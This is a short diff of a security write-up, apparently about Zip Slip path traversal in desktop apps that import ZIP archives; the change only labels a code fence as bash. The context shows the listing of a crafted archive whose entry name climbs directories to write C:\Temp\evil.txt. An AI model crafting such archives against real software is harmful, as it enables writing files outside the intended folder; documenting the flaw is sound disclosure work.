@@ -16,7 +16,7 @@ Desktop applications accepting user-supplied ZIP archives as import inputs (comp
 
 ### Step 1 — Craft Malicious ZIP
 
-```
+```bash
 $ 7z l zip-slip-win.zip
    good.txt                                      # benign entry
    ..\..\..\..\..\..\Temp\evil.txt               # traversal entry → C:\Temp\evil.txt
